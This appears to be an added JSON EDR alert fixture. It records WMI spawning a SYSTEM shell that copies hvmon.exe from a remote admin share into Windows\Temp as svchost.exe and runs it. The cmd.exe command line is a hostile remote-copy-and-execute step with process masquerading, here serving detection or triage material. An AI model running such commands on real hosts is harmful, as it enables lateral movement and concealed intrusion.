@@ -1,0 +1,33 @@
+{
+ "alert_id": "HOLD5-20",
+ "title": "WMI-launched shell copied and started a program in Windows\\Temp",
+ "source": "EDR",
+ "host": "SRV-HV-05",
+ "description": "WmiPrvSE.exe started cmd.exe, which copied a file and ran it.",
+ "process_events": [
+  {
+   "timestamp": "2026-12-12T03:20:00Z",
+   "pid": 1820,
+   "ppid": 760,
+   "image": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+   "command_line": "WmiPrvSE.exe -Embedding",
+   "user": "NT AUTHORITY\\SYSTEM"
+  },
+  {
+   "timestamp": "2026-12-12T03:20:11Z",
+   "pid": 9040,
+   "ppid": 1820,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe /c copy \\\\10.30.1.15\\tools$\\hvmon.exe C:\\Windows\\Temp\\svchost.exe && C:\\Windows\\Temp\\svchost.exe -k netsvcs",
+   "user": "NT AUTHORITY\\SYSTEM"
+  },
+  {
+   "timestamp": "2026-12-12T03:20:14Z",
+   "pid": 9066,
+   "ppid": 9040,
+   "image": "C:\\Windows\\Temp\\svchost.exe",
+   "command_line": "C:\\Windows\\Temp\\svchost.exe -k netsvcs",
+   "user": "NT AUTHORITY\\SYSTEM"
+  }
+ ]
+}
